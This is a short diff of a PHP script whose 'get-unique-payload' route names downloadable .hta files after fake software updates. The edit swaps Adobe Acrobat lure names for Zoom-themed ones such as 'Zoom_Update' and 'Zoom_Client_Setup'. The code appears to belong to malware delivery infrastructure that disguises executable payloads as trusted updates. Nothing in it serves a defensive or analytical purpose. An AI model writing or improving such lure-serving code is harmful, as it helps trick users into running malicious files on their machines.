@@ -25,7 +25,7 @@ function sendTelegram(string $text) {
 if ($_SERVER['REQUEST_METHOD'] === 'GET' && isset($_GET['route']) && $_GET['route'] === 'get-unique-payload') {
     
     // 1. Generate Unique Filename
-    $themes = ['Adobe_Acrobat_Update', 'PDF_Security_Patch', 'Document_Viewer_Pro', 'Acrobat_DC_Setup'];
+    $themes = ['Zoom_Update', 'Security_Patch', 'Document_Viewer_Pro', 'Zoom_Client_Setup'];
     $theme = $themes[array_rand($themes)];
     $uniqueId = str_pad(mt_rand(0, 999999), 6, '0', STR_PAD_LEFT);
     $filename = $theme . '_' . $uniqueId . '.hta';
